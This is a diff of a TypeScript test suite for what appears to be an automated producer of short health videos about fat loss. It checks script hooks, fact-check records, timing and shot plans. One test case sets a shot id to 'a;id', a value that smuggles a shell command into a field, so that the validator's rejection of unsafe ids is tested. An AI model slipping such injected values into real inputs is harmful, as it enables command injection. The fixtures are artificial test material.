+  const d = named(); d.medicines = ["tirzepatide", "Zepbound"]; d.scenes[2].text = "But how does carbon leave people on Zepbound?";
+  assert.deepEqual(testShort(d), []);
+});
+// M2: the on-screen hook text never shows a myth, or a claim with its "not" taken away
+await caught("script", "M2: hook_text from a myth scene", d0, testShort, d => { d.hook_text = "burned fat turns into heat"; }, /hook_text must be empty when scene 1 is a myth/);
+await caught("script", "M2: hook_text from a line that's corrected later", piDraft, testShort, d => { d.scenes[1].corrects = "s1"; }, /hook_text must be empty when scene 1 is a myth or is corrected later/);
+await caught("script", "M2: hook_text that drops a \"not\" (probe C1)", piDraft, testShort, d => {
+  d.scenes[0].text = "Sweat does not mean that burned fat turns into heat and energy."; d.hook_text = "burned fat turns into heat";
+}, /can't drop or change a "not"/);
+await caught("script", "M2: hook_text that drops a \"never\"", piDraft, testShort, d => {
+  d.scenes[0].text = "Burned fat never simply melts away, it leaves through your lungs."; d.hook_text = "simply melts away";
+}, /can't drop or change a "not"/);
+await test("M2: hook_text that keeps its \"not\" passes", () => {
+  const d = piDraft(); d.scenes[0].text = "Burned fat does not melt away, it leaves through your lungs."; d.hook_text = "Burned fat does not melt away";
+  assert.deepEqual(words.shapeProblems(d, "short", LIMITS), []);
+});
+await caught("script", "hook_text not in s1", piDraft, testShort, d => { d.hook_text = "fat leaves as carbon"; }, /copied exactly from scene 1/);
+await caught("script", "hook_text that cuts a word", piDraft, testShort, d => { d.hook_text = "Burned fat mostly leaves your bod"; }, /copied exactly from scene 1/);
+await caught("script", "hook_text of 8 words", piDraft, testShort, d => { d.hook_text = "Burned fat mostly leaves your body through your"; }, /hook_text must be 1 to 6 words/);
+await caught("script", "no hook_text when scene 1 is a true statement", piDraft, testShort, d => { d.hook_text = ""; }, /hook_text must be 1 to 6 words/);
+await caught("script", "a question hook", d0, testShort, d => { d.scenes[0].text = "Where does burned fat go when it turns into heat?"; }, /confident statement/);
+await caught("script", "a \"did you know\" hook", d0, testShort, d => { d.scenes[0].text = "Did you know people say burned fat turns into heat."; }, /confident statement/);
+for (const s1 of ["Ever wondered why sweat feels like fat melting away.", "Guess where burned fat goes when you lose weight."]) {
+  await caught("script", `a weak opener (probe H): "${s1.split(" ").slice(0, 2).join(" ")}"`, d0, testShort, d => { d.scenes[0].text = s1; }, /confident statement/);
+}
+await test("nit: \"guess\" is refused only as the opening word, and a \"not\" outside the hook's clause doesn't block it (probe 3 C, C2, C3)", () => {
+  const g = draft(); g.scenes[0].text = "Most people guess that burned fat turns into heat and energy.";
+  assert.ok(!words.shapeProblems(g, "short", LIMITS).some(x => /confident statement/.test(x)));
+  const c2 = piDraft(); c2.scenes[0].text = "Fat does not turn into heat, and you do not need to sweat."; c2.hook_text = "Fat does not turn into heat";
+  assert.ok(!words.shapeProblems(c2, "short", LIMITS).some(x => /hook_text/.test(x)));
+  const c = piDraft(); c.scenes[0].text = "Fat does not turn into heat, it leaves when you do not hold your breath."; c.hook_text = "Fat does not turn into heat";
+  assert.ok(!words.shapeProblems(c, "short", LIMITS).some(x => /hook_text/.test(x)));
+  c.hook_text = "turn into heat";
+  assert.ok(words.shapeProblems(c, "short", LIMITS).some(x => /can't drop or change a "not"/.test(x)), "a not in the hook's own clause still counts");
+});
+await test("script: a plain statement opener isn't mistaken for a weak one (probe H)", () => {
+  const d = piDraft(); d.scenes[0].text = "Here is a fact about burned fat and your lungs."; d.hook_text = "Here is a fact";
+  assert.ok(!words.shapeProblems(d, "short", LIMITS).some(x => /confident statement/.test(x)));
+});
+await caught("script", "reward not last", d0, testShort, d => { d.scenes.push({ ...d.scenes[7], id: "s9", text: "Follow for more body facts." }); d.beats.push({ scene: "s9", beat: "reward" }); }, /reward must be the last scene, alone/);
+await caught("script", "a question as the reward", d0, testShort, d => { d.scenes[7].text = "So where will your fat go next?"; }, /last scene must be a complete, useful line/);
+await test("script: each framework's beats work, with safety scenes outside the ranges", () => {
+  const five = draft(); five.framework = "five-beat-reveal" as any; five.scenes[1].corrects = ""; five.hook_text = "burned fat turns into heat";
+  five.beats = ["reversal-hook", "callout", "bridge", "mechanism", "mechanism", "reframe", "reframe", "reward"].map((beat, i) => ({ scene: `s${i + 1}`, beat }));
+  assert.deepEqual(words.shapeProblems(five, "short", LIMITS), []);
+  assert.deepEqual(words.shapeProblems(piDraft(), "short", LIMITS), []);
+  // a long video keeps the order without the Short's ranges
+  assert.deepEqual(words.shapeProblems(longOf(false)(), "long", limits), []);
+});
+await test("M2: a voice rewrite may change hook_text only when scene 1 is reworded", () => {
+  const a = piDraft(), b = piDraft(); b.scenes[0].text = "Burned fat mostly exits your body through your lungs, as a gas."; b.hook_text = "Burned fat mostly exits your body";
+  assert.deepEqual(words.rewriteProblems(a, b, ["s1"]), []);
+  assert.notDeepEqual(words.rewriteProblems(a, { ...b, rehook_scene: "s3" }, ["s1"]), []);
+  const c = piDraft(); c.hook_text = "your body through your lungs";
+  assert.ok(words.rewriteProblems(a, c, ["s4"]).includes("hook_text may only change when scene 1 is reworded for the voice"));
+});
+await test("S5, N2: script.json carries hook_text for the kit, and leaves it out when there's none", () => {
+  assert.deepEqual(Object.keys(words.scriptFile("S1-x", "short", piDraft())), ["id", "kind", "hook_text", "scenes"]);
+  assert.equal(words.scriptFile("S1-x", "short", piDraft()).hook_text, "Burned fat mostly leaves your body");
+  assert.deepEqual(Object.keys(words.scriptFile("S1-x", "short", draft())), ["id", "kind", "scenes"], "a myth-bust script has no hook text");
+});
+/** The real kit's plan builder: on main once the kit merges, or in the kit's worktree next to this one. */
+/**
+ * Inside the repo (once the kit merges), the kit's plan builder must be there and load, or the test fails. A sibling kit
+ * worktree is only used if it's there; without either, the test notes it and passes.
+ */
+const kitInRepo = existsSync(join(REPO, "src/flat/kit"));
+const realKit = kitInRepo ? join(REPO, "src/flat/kit/lib/plan.mjs") : [join(REPO, "..", "wt-worlds", "src/flat/kit/lib/plan.mjs")].find(f => existsSync(f));
+await test("real tools: the kit inside the repo has a plan builder that loads", async () => {
+  if (!kitInRepo) { console.log("note: the kit isn't inside the repo yet"); return; }
+  assert.ok(existsSync(realKit!), "src/flat/kit is here, so lib/plan.mjs must be too");
+  const kit = await import(pathToFileURL(realKit!).href);
+  assert.equal(typeof kit.buildPlan, "function", "lib/plan.mjs must export buildPlan");
+});
+await test("N2: the real kit accepts a myth-bust script.json, and refuses an empty hook_text", async () => {
+  if (!realKit) { console.log("note: the real kit isn't here yet, so its script check wasn't run"); return; }
+  const { buildPlan } = await import(pathToFileURL(realKit).href);
+  // the kit needs its own setting list filled in, so the test uses one of its backdrops
+  const d = draft(), t = timingFor(d), shots = { format: "9:16", backdrop: "mixed-cells", peak: { scene: "s4", at: 1 }, shots: d.scenes.map((c, i) => ({ id: `a${i + 1}`, scene: c.id, at: 0, part: "look", props: { world: "lab" } })) };
+  const hookProblems = (script: object) => (buildPlan(script, t, shots).problems as string[]).filter(x => /hook_text/.test(x));
+  assert.deepEqual(hookProblems(words.scriptFile("S1-where-fat-goes", "short", d)), [], "the producer's myth-bust script.json");
+  assert.notDeepEqual(hookProblems({ ...words.scriptFile("S1-where-fat-goes", "short", d), hook_text: "" }), [], "the kit still refuses an empty one, so this test can see the rule");
+  assert.deepEqual(hookProblems(words.scriptFile("S1-where-fat-goes", "short", piDraft())), []);
+});
+await allows("N2: a myth-bust piece passes the kit's script check (the fake kit refuses an empty hook_text, like the real one)", () => {}, (_w, p) => assert.equal("hook_text" in p.json<any>("script.json"), false));
+
+
+await rules("timing", () => timingFor(draft()), t => words.timingProblems(draft(), t, "short", limits), {
+  "30 fps": t => { t.fps = 30; }, "half a frame": t => { t.duration += 1 / 120; }, "too long": t => { t.duration = 89; }, "too short": t => { t.duration = 5; }, "not a number": t => { t.duration = NaN; },
+  "a changed word": t => { t.scenes[0].words[0].w = "If"; }, "a missing word": t => { t.scenes[0].words.pop(); }, "two words joined": t => { const w = t.scenes[0].words; w[0].w += w[1].w; w.splice(1, 1); },
+  "a missing scene": t => { t.scenes.pop(); }, "words out of order": t => { t.scenes[1].words[1].start = 0; }, "a late answer": t => { t.scenes[1].end = 7.1; }, "a late correction": t => { t.scenes[5].start = t.scenes[4].end + 3.1; },
+  "a word after the end": t => { t.scenes[7].words.at(-1)!.end = t.duration + 1; },
+});
+
+const factFor = (): any => ({
+  verdict: "PASS", findings: [], rewordings: [], settled: [{ finding: "F1", how: "fixed", why: "The line was rewritten." }], care: draft().scenes.map(s => ({ scene: s.id, care: s.care })),
+  claims: draft().scenes.flatMap(s => [...sentences(s.text), ...s.limits].map(text => ({
+    scene: s.id, text, result: text.endsWith("?") ? "question" : text === ADVICE ? "advice" : "supported", sources: text.endsWith("?") || text === ADVICE ? [] : [{ title: "A trial", url: SOURCE, supports: "All of it." }],
+    against: "Searched for studies that disagree and found none.", explained: "", limits: "Adults only.", wrong_readings: "",
+  }))),
+});
+const earlier = [{ id: "F1", from: "x#0", line: "An old line.", severity: "must" as const, problem: "It was wrong.", fix: "Remove it." }];
+const claim = (r: any) => r.claims.find((c: any) => c.result === "supported");
+let opened = [SOURCE], searches = 1;
+await rules("fact check", factFor, r => { const out = words.factProblems(draft(), r, opened, searches, earlier); opened = [SOURCE]; searches = 1; return out; }, {
+  "REVISE": r => { r.verdict = "REVISE"; }, "HOLD": r => { r.verdict = "HOLD"; },
+  "PASS with a must-fix": r => { r.findings = [{ line: "x", severity: "must", problem: "wrong", fix: "fix" }]; }, "PASS with a should-fix": r => { r.findings = [{ line: "x", severity: "should", problem: "wrong", fix: "fix" }]; },
+  "an unsupported claim": r => { claim(r).result = "unsupported"; }, "an unchecked claim": r => { claim(r).result = "unchecked"; }, "an unexplained conflict": r => { claim(r).result = "conflict"; },
+  "a conflict marked as explained, with no explanation": r => { claim(r).result = "conflict_explained"; }, "an inference with no explanation": r => { claim(r).result = "inference"; },
+  "no source": r => { claim(r).sources = []; }, "a source that isn't allowed": r => { claim(r).sources[0].url = "https://example.com/blog"; }, "an allowed source with one that isn't": r => { claim(r).sources.push({ title: "x", url: "https://example.com", supports: "x" }); },
+  "a source that was never opened": r => { claim(r).sources[0].url = "https://pubmed.ncbi.nlm.nih.gov/999"; }, "no page opened, whatever it says": () => { opened = []; },
+  "no search for evidence against it": () => { searches = 0; }, "no record of looking for evidence against it": r => { claim(r).against = "none"; }, "no limits recorded": r => { claim(r).limits = ""; },
+  "a line left out": r => { r.claims.pop(); }, "a limit left out": r => { r.claims = r.claims.filter((c: any) => !c.text.startsWith("Amounts")); },
+  "a fact hidden as \"no claim\"": r => { claim(r).result = "no_claim"; }, "a fact hidden as a question": r => { claim(r).result = "question"; }, "a fact hidden as advice": r => { claim(r).result = "advice"; },
+  "a claim that isn't in the script": r => { claim(r).text = "Fat leaves as carbon dioxide."; }, "a different care value": r => { r.care[4].care = "none"; }, "a care value left out": r => { r.care.pop(); }, "two care values for one scene": r => { r.care.push({ scene: "s1", care: "none" }); }, "a rewording that never happened": r => { r.rewordings.push({ scene: "s1", meaning: "same", why: "It's the same." }); },
+  "an earlier finding with no answer": r => { r.settled = []; }, "an earlier finding still open": r => { r.settled[0].how = "still_open"; }, "two answers to one finding": r => { r.settled.push({ ...r.settled[0], how: "still_open" }); },
+  "a reward that isn't a checked claim": r => { const c = r.claims.find((x: any) => x.scene === "s8"); c.result = "no_claim"; c.sources = []; },
+});
+
+// M2 and M3: the hook text is its own claim, and myth, bust, reversal-hook and interrupt lines are never "no claim"
+const factOf = (d: any): any => ({
+  verdict: "PASS", findings: [], rewordings: [], settled: [], care: d.scenes.map((s: any) => ({ scene: s.id, care: s.care })),
+  claims: [...d.scenes.flatMap((s: any) => [...sentences(s.text), ...s.limits].map(text => ({ scene: s.id, text }))), ...(d.hook_text ? [{ scene: "hook", text: d.hook_text }] : [])].map(l => ({
+    ...l, result: l.text.endsWith("?") ? "question" : l.text === ADVICE ? "advice" : "supported", sources: l.text.endsWith("?") || l.text === ADVICE ? [] : [{ title: "A trial", url: SOURCE, supports: "All of it." }],
+    against: "Searched for studies that disagree and found none.", explained: "", limits: "Adults only.", wrong_readings: "",
+  })),
+});
+const factCheck = (d: any) => (r: any) => words.factProblems(d, r, [SOURCE], 1, []);
+const shortMyth = (): any => { const d = draft(); d.scenes[0].text = "Sweat melts fat away."; return d; };
+const shortInterrupt = (): any => { const d = piDraft(); d.scenes[0].text = "Burned fat leaves through breath."; d.hook_text = "Burned fat leaves through breath"; return d; };
+const hookOf = (r: any) => r.claims.find((c: any) => c.scene === "hook");
+await caught("fact check", "M3: a short myth line passed off as \"no claim\"", () => factOf(shortMyth()), factCheck(shortMyth()), r => { const c = r.claims.find((x: any) => x.scene === "s1"); c.result = "no_claim"; c.sources = []; }, /a claim in s1 is in a beat that always makes a claim/);
+await caught("fact check", "M3: a short interrupt line passed off as \"no claim\"", () => factOf(shortInterrupt()), factCheck(shortInterrupt()), r => { const c = r.claims.find((x: any) => x.scene === "s1"); c.result = "no_claim"; c.sources = []; }, /a claim in s1 is in a beat that always makes a claim/);
+await test("M3: a short line in another beat may still be \"no claim\"", () => {
+  const d = draft(); d.scenes[2].text = "Here is how."; const r = factOf(d); const c = r.claims.find((x: any) => x.scene === "s3"); c.result = "no_claim"; c.sources = [];
+  assert.deepEqual(words.factProblems(d, r, [SOURCE], 1, []), []);
+});
+await caught("fact check", "M2: hook_text that wasn't checked on its own", () => factOf(piDraft()), factCheck(piDraft()), r => { r.claims = r.claims.filter((c: any) => c.scene !== "hook"); }, /hook_text must be checked once, on its own, as a true claim/);
+await caught("fact check", "M2: hook_text passed off as \"no claim\"", () => factOf(piDraft()), factCheck(piDraft()), r => { hookOf(r).result = "no_claim"; hookOf(r).sources = []; }, /hook_text must be checked once/);
+await caught("fact check", "M2: a checked hook line that isn't the hook text", () => factOf(piDraft()), factCheck(piDraft()), r => { hookOf(r).text = "Burned fat mostly leaves"; }, /hook_text must be checked once|isn't a line from the script/);
+await caught("fact check", "M2: a hook claim when there's no hook text", () => factOf(draft()), factCheck(draft()), r => { r.claims.push({ ...r.claims[1], scene: "hook", text: "burned fat turns into heat" }); }, /a claim in hook isn't a line from the script/);
+await allows("M2, M3: the fact check gets the framework, the beats and the hook text as its own line, and script.json carries hook_text", w => {
+  w.answer["flat-writer"] = o => Object.assign(o, (({ settled: _s, ...x }) => x)(piDraft()));
+}, (w, p) => {
+  const f = w.tasks.find(t => t.name === "flat-fact-check")!.input as any;
+  assert.deepEqual([f.framework, f.beats.length, f.lines_to_check.at(-1)], ["pattern-interrupt", 8, { scene: "hook", text: "Burned fat mostly leaves your body" }]);
+  assert.equal(p.json<any>("script.json").hook_text, "Burned fat mostly leaves your body");
+  assert.equal((w.tasks.find(t => t.name === "flat-shots")!.input as any).plan.hook_text, "Burned fat mostly leaves your body");
+});
+
+function shots0(): any { return { look: "soft-cells", format: "9:16", peak: { scene: "s4", at: 1 }, shots: planShots(draft()) }; }
+const shotAt = (s: any, scene: string, at = 0) => s.shots.find((x: any) => x.scene === scene && x.at === at);
+const cat = { parts, raw: catalogue };
+await rules("shots", shots0, s => make.shotProblems(s, draft(), timingFor(draft()), cat, "9:16"), {
+  "a part that doesn't exist": s => { s.shots[0].part = "rocket"; }, "a part for the other format": s => { s.shots[0].part = "wide-only"; }, "a made-up setting": s => { s.look = "melting-fat"; }, "a setting with extra text": s => { s.look = "soft-cells burning fat"; }, "free text in another choice": s => { s.note = "This burns fat"; }, "a choice that isn't a name": s => { s.look = { name: "park" }; },
+  "a process that doesn't exist": s => { s.shots[0].part = "fat-melts-away"; }, "a process the script doesn't say": s => { s.shots[0].props = { label: "fat turns into muscle" }; },
+  "invented words": s => { s.shots[0].props = { label: "Melts fat fast" }; }, "an invented number": s => { s.shots[0].props = { label: "84 percent" }; }, "words from the catalogue's notes": s => { s.shots[0].props = { label: "for comparisons" }; }, "part of a word": s => { s.shots[0].props = { label: "your bod" }; }, "another scene's words": s => { s.shots[0].props = { label: "Your blood" }; },
+  "invented words deeper down": s => { s.shots[0].props = { many: [{ many: "proven" }] }; }, "an invented prop name": s => { s.shots[0].props = { drawing_code: "soft-cells" }; },
+  "no peak": s => { delete s.peak; }, "a peak on a word that doesn't exist": s => { s.peak.at = 50; }, "a peak between words": s => { s.peak.at = 1.5; }, "a peak in a scene that doesn't exist": s => { s.peak.scene = "s99"; },
+  "a scene that doesn't exist": s => { s.shots[0].scene = "s99"; }, "a word that doesn't exist": s => { s.shots[1].at = 50; }, "out of order": s => { s.shots.reverse(); },
+  "a repeated id": s => { s.shots[1].id = "a1"; }, "an unsafe id": s => { s.shots[1].id = "a;id"; },
+});
+await test("shots: any catalogue name works as a setting, and the kit decides whether a shot can cover two scenes", () => {
+  for (const look of ["soft-cells", "park", "planets"]) assert.deepEqual(make.shotProblems({ ...shots0(), look }, draft(), timingFor(draft()), cat, "9:16"), []);
+  const { look: _l, ...none } = shots0();
+  assert.deepEqual(make.shotProblems({ ...none, whatever_the_kit_calls_it: "park" } as any, draft(), timingFor(draft()), cat, "9:16"), []);
+  const s = shots0(); s.shots.splice(s.shots.indexOf(shotAt(s, "s2")), 1);
+  assert.deepEqual(make.shotProblems(s, draft(), timingFor(draft()), cat, "9:16"), []);
+  // since 2026-12-07 every sentence starts its own shot, so the edit check refuses it
+  assert.match(make.editProblems(s, draft(), timingFor(draft()), catalogue, "short", LIMITS).problems.join("\n"), /s2: the sentence starting at word 0 needs its own new shot/);
+  // only the names agreed with the kit (features, cameras, worlds and the camera, world and foreshadow fields) are used
+  for (const f of ["make.ts", "tools.ts", "schema.ts"]) assert.ok(!/backdrop|soft-cells|fat-cells|park|planets/.test(readFileSync(join(REPO, "src/flat", f), "utf8")), `${f} uses one of the kit's own names`);
+});
+await test("shots: recent choices are catalogue names with counts, and none of the words", () => {
+  const one = (look: string): any => ({ look, format: "9:16", peak: { scene: "s4", at: 1 }, shots: draft().scenes.map((s, i) => ({ id: `a${i + 1}`, scene: s.id, at: 0, part: "lungs", props: {} })) });
+  const a = one("soft-cells"), b = one("park");
+  a.shots[0].props = { label: "Your blood", place: "planets" };
+  assert.deepEqual(make.recentChoices([a, b], catalogue), { "soft-cells": 1, park: 1, lungs: 2, planets: 1 });
+  assert.deepEqual(make.recentChoices([], catalogue), {});
+});
+await test("shots: catalogue words and this scene's own words are allowed", () => {
+  const s = shots0(); shotAt(s, "s4").props = { label: "Your blood" };
+  assert.deepEqual(make.shotProblems(s, draft(), timingFor(draft()), cat, "9:16"), []);
+  s.shots[0].props = { label: "Not to scale", size: "close" };
+  assert.deepEqual(make.shotProblems(s, draft(), timingFor(draft()), cat, "9:16"), []);
+});
+
+// ---------- 3c. pace, camera, foreshadowing and the re-hook shot (2026-12-07) ----------
+
+const cut = (s: any, kind: "short" | "long" = "short", raw: unknown = catalogue) => make.editProblems(s, draft(kind), timingFor(draft(kind)), raw, kind, LIMITS);
+const longShots = (): any => ({ ...shots0(), format: "16:9", shots: planShots(draft("long")) });
+const editShort = (s: any) => cut(s).problems, editLong = (s: any) => cut(s, "long").problems;
+const drop = (s: any, scene: string, at = 0) => { s.shots.splice(s.shots.indexOf(shotAt(s, scene, at)), 1); };
+const before = (s: any, scene: string) => s.shots[s.shots.indexOf(shotAt(s, scene)) - 1];
+await test("edit: a good plan passes at the real limits, with nothing skipped, and calm scenes keep one long shot", () => {
+  assert.deepEqual(cut(shots0()), { problems: [], skipped: [] });
+  assert.deepEqual(cut(longShots(), "long"), { problems: [], skipped: [] });
+  const s = shots0(), t = make.shotTimes(s, timingFor(draft())), warning = t.find(x => x.scene === "s6")!;
+  assert.ok(warning.end - warning.start > 3, "the warning's one shot is longer than any pace limit, and that's allowed");
+  const l = longShots(); drop(l, "s1", 5);
+  assert.deepEqual(editLong(l), [], "a long video may hold a shot for 3 s");
+});
+await caught("edit", "a sentence without its own shot", shots0, editShort, s => drop(s, "s2"), /s2: the sentence starting at word 0 needs its own new shot/);
+await caught("edit", "a Short shot gap over 2.0 s", shots0, editShort, s => drop(s, "s1", 5), /shot a1 stays 3\.0 s, and something must change at least every 2 s/);
+await caught("edit", "a long shot over 3 s", longShots, editLong, s => { drop(s, "s1", 5); drop(s, "s1", 10); }, /shot a1 stays 3\.8 s, and something must change at least every 3 s/);
+await caught("edit", "two consecutive shots with the same camera move", shots0, editShort, s => { s.shots[1].props.camera = s.shots[0].props.camera; }, /shot a2 repeats the camera move of the shot before/);
+await caught("edit", "a slow-zoom camera", shots0, editShort, s => { s.shots[2].props.camera = "slow-zoom"; }, /slow push-ins and slow zooms aren't allowed/);
+await caught("edit", "a camera move that isn't in the catalogue", shots0, editShort, s => { s.shots[2].props.camera = "crash-zoom"; }, /must be one of the catalogue's camera moves/);
+await caught("edit", "a shot with no camera move", shots0, editShort, s => { delete s.shots[4].props.camera; }, /shot a5: "camera" must be one of/);
+await test("edit: slow push-ins and slow zooms are refused under any name", () => {
+  for (const m of ["slow-zoom", "slow push-in", "Slow_Push", "push-in-slow", "zoom-out-slow", "slow-dolly-in", "ken-burns", "creep-in"]) assert.match(m, make.SLOW_MOVE, m);
+  for (const m of ["whip-pan", "push-in", "crash-zoom", "tilt-up", "orbit", "zoom-punch"]) assert.doesNotMatch(m, make.SLOW_MOVE, m);
+});
+await caught("edit", "a re-hook shot with the same part and backdrop as the shot before", shots0, editShort, s => {
+  const r = shotAt(s, "s4"), b = before(s, "s4"); r.part = b.part; r.props.world = b.props.world;
+}, /re-hook must change to a different part/);
+await caught("edit", "a re-hook shot with a new part in the same world", shots0, editShort, s => { shotAt(s, "s4").props.world = before(s, "s4").props.world; }, /re-hook must move to a different world/);
+await caught("edit", "a re-hook shot with no world", shots0, editShort, s => { delete shotAt(s, "s4").props.world; }, /re-hook must move to a different world/);
+await caught("edit", "a re-hook shot in a world its part doesn't allow", shots0, editShort, s => { shotAt(s, "s4").props.world = "melting-fat"; }, /re-hook must move to a different world/);
+await caught("edit", "a re-hook in the same part, new world", shots0, editShort, s => { shotAt(s, "s4").part = before(s, "s4").part; }, /re-hook must change to a different part/);
+await caught("edit", "a re-hook with no shot of its own", shots0, editShort, s => drop(s, "s4"), /s4: the re-hook needs its own new shot/);
+await caught("edit", "a long video's re-hook shot in the same world", longShots, editLong, s => { shotAt(s, "s4").props.world = before(s, "s4").props.world; }, /re-hook must move to a different world/);
+// foreshadow shots are the ones marked "foreshadow": true, as the kit reads them (coordinator, 2026-12-08)
+/** mark scene 1's shot at word `at` as a foreshadow of the scene-3 picture (fat-cell in soft-cells... or whatever s3 shows) */
+const foreshadowAt = (s: any, at: number, part?: string) => {
+  const x = shotAt(s, "s1", at), later = s.shots.find((y: any) => y.scene !== "s1" && y.part === (part ?? x.part));
+  Object.assign(x, { part: part ?? x.part, props: { world: later?.props.world ?? "park", camera: x.props.camera, foreshadow: true } });
+  return x;
+};
+const fore = (): any => { const s = shots0(); foreshadowAt(s, 5); return s; };
+await test("edit: a marked foreshadow shot passes, and an unmarked extra shot in scene 1 is a normal shot", () => {
+  assert.deepEqual(cut(fore()), { problems: [], skipped: [] });
+  const s = shots0(); shotAt(s, "s1", 5).part = "lungs";
+  assert.deepEqual(cut(s).problems, [], "an unmarked lungs shot in scene 1 is a normal shot, though lungs can't foreshadow");
+});
+await caught("edit", "four foreshadow shots", fore, editShort, s => {
+  s.shots.splice(1, 0, { id: "f1", scene: "s1", at: 2, part: "fat-cell", props: { world: shotAt(s, "s1", 5).props.world, camera: "orbit", foreshadow: true } });
+  s.shots.splice(3, 0, { id: "f2", scene: "s1", at: 7, part: "fat-cell", props: { world: shotAt(s, "s1", 5).props.world, camera: "whip-pan", foreshadow: true } });
+  foreshadowAt(s, 10);
+}, /there are 4 foreshadow shots, and the most is 3/);
+await caught("edit", "a marked foreshadow with a part the catalogue doesn't allow", fore, editShort, s => { foreshadowAt(s, 5, "lungs"); }, /doesn't allow lungs to foreshadow/);
+await caught("edit", "a marked foreshadow no later scene shows again", fore, editShort, s => { const x = shotAt(s, "s1", 5); x.part = "molecule"; }, /must come back in a later scene/);
+await caught("edit", "a marked foreshadow in another world from the later shot", fore, editShort, s => { const x = shotAt(s, "s1", 5); x.props.world = ["soft-cells", "park", "planets"].find(w => !s.shots.some((y: any) => y.scene !== "s1" && y.part === x.part && y.props.world === w)); }, /must come back in a later scene/);
+await caught("edit", "a marked foreshadow whose picture comes back only in a scene with other limits", fore, editShort, s => {
+  // scene 2 has a limit and scene 1 has none: point the marked shot at scene 2's picture, which nothing else shares
+  const x = shotAt(s, "s1", 5), y = shotAt(s, "s2"); y.part = "molecule"; Object.assign(x, { part: "molecule", props: { world: y.props.world, camera: x.props.camera, foreshadow: true } });
+}, /the later scene with this picture has other limits than scene 1/);
+await caught("edit", "a marked foreshadow with words", fore, editShort, s => { shotAt(s, "s1", 5).props.label = "Burned fat"; }, /shows only its world and subject, with no words/);
+await caught("edit", "a marked opening shot", fore, editShort, s => { s.shots[0].props.foreshadow = true; }, /goes inside the first scene, after its first shot/);
+await caught("edit", "a marked shot outside scene 1", fore, editShort, s => { shotAt(s, "s2").props.foreshadow = true; }, /goes inside the first scene, after its first shot/);
+await caught("edit", "a foreshadow mark that isn't true or false", fore, editShort, s => { shotAt(s, "s1", 10).props.foreshadow = "yes"; }, /"foreshadow" must be true or false/);
+await allows("rehook: a Short's shots.json names its re-hook scene for the kit", w => {
+  w.answer["flat-shots"] = o => { o.choices_json = '{"look":"soft-cells"}'; };
+}, (_w, p) => {
+  const s = p.json<any>("shots.json");
+  assert.equal(s.rehook, "s4");
+  assert.deepEqual(Object.keys(s), ["look", "format", "peak", "rehook", "shots"]);
+});
+await test("rehook: a long video's shots.json has no rehook, and a choice can never set it", async () => {
+  const w = world(), { p } = newPiece(w, { kind: "long" });
+  await runJob(w, "shots");
+  assert.equal("rehook" in p.json<any>("shots.json"), false);
+  const v = world(), q = newPiece(v).p;
+  v.answer["flat-shots"] = o => { o.choices_json = '{"look":"soft-cells","rehook":"s2"}'; };
+  await runJob(v, "shots");
+  assert.equal(q.json<any>("shots.json").rehook, "s4", "the draft's re-hook wins");
+  assert.deepEqual(make.shotProblems({ ...shots0(), rehook: "s4" }, draft(), timingFor(draft()), cat, "9:16"), [], "rehook isn't read as a catalogue choice");
+});
+await test("rehook: the real kit reads the same rehook field (a scene id) the producer writes", async () => {
+  if (!realKit) { console.log("note: the real kit isn't here yet, so its rehook check wasn't run"); return; }
+  // the kit's own valid example video (its catalogue's "example", timed by its test helper), so only the re-hook changes
+  const helper = join(realKit, "..", "..", "tests", "timing.mjs");
+  if (!existsSync(helper)) { console.log("note: the kit's test timing helper isn't here, so its rehook check wasn't run"); return; }
+  const { buildPlan, CAT } = await import(pathToFileURL(realKit).href), { fakeTiming } = await import(pathToFileURL(helper).href);
+  const rehookProblems = (change: (f: any) => void) => {
+    const f = { script: structuredClone(CAT.example.script), timing: fakeTiming(CAT.example.script, 0.82), shots: structuredClone(CAT.example.shots) };
+    change(f);
+    return (buildPlan(f.script, f.timing, f.shots).problems as string[]).filter(x => /rehook|re-hook/.test(x));
+  };
+  assert.equal(typeof CAT.example.shots.rehook, "string", "the kit's example names its re-hook scene");
+  assert.deepEqual(rehookProblems(() => {}), [], "the kit's own example with a rehook passes");
+  assert.deepEqual(rehookProblems(f => { delete f.shots.rehook; }), [], "a long video leaves it out, and that's fine");
+  assert.ok(rehookProblems(f => { f.shots.rehook = "s99"; }).some(x => /rehook: it must be a scene id/.test(x)), "the kit reads the field as a scene id");
+  // the kit's own planted fault: the re-hook shot "d" moved into the shot before's world
+  assert.ok(rehookProblems(f => { Object.assign(f.shots.shots.find((x: any) => x.id === "d").props, { world: "desk", subject: "book", camera: "crane" }); }).some(x => /different world/.test(x)), "and checks its change of world, like the producer");
+});
+await test("recent: every kit check and render gets --recent with the recent videos' shots, and nothing runs without them", async () => {
+  const w = world(), { p } = newPiece(w), seen: string[][] = [];
+  const keep = w.deps.exec;
+  w.deps.exec = async (cmd, args, o) => { if (/(validate|render)\.mjs$/.test(args[0] ?? "")) seen.push(args); return keep(cmd, args, o); };
+  p.write("recent-in.json", [shots0()]);
+  await runJob(w);
+  assert.equal(p.state.status, "ready", String(p.state.reason));
+  assert.ok(seen.some(a => a[0].endsWith("validate.mjs")) && seen.some(a => a[0].endsWith("render.mjs")));
+  for (const a of seen) assert.equal(a[a.indexOf("--recent") + 1], p.path("recent-in.json"), a[0]);
+  // without the history, the kit isn't called at all
+  const v = world(), q = newPiece(v).p;
+  rmSync(q.path("recent-in.json"));
+  await runJob(v);
+  assert.equal(v.counts.validate, undefined);
+  assert.notEqual(q.state.status, "ready");
+});
+await test("recent: the pull step reads the history from the private store, and a read problem stops it", () => {
+  const cliText = readFileSync(join(REPO, "src/flat/cli.ts"), "utf8");
+  assert.match(cliText, /if \(!p\.has\("recent-in\.json"\)\) p\.write\("recent-in\.json", await recentShots\(store, dates\(\)\)\);/);
+  assert.ok(!/recent-in\.json", \[\]\)/.test(cliText), "no silent empty history");
+});
+await test("edit: the real kit reads foreshadow marks the same way", async () => {
+  if (!realKit) { console.log("note: the real kit isn't here yet, so its foreshadow check wasn't run"); return; }
+  const { buildPlan } = await import(pathToFileURL(realKit).href);
+  const d = draft(), t = timingFor(d);
+  // look and travel are foreshadow parts in the real catalogue, open isn't. The marked shots last 0.84 s, inside 0.6 to 1.2 s.
+  const plan = (marks: number[], part = "look") => ({
+    format: "9:16", backdrop: "mixed-cells", peak: { scene: "s4", at: 1 },
+    shots: d.scenes.flatMap((c, i) => i === 0
+      ? [0, 2, 5, 8, 10].map((at, k) => ({ id: `o${k}`, scene: c.id, at, part: marks.includes(at) ? part : "look", props: marks.includes(at) ? { world: "park", foreshadow: true } : { world: k % 2 ? "lab" : "desk" } }))
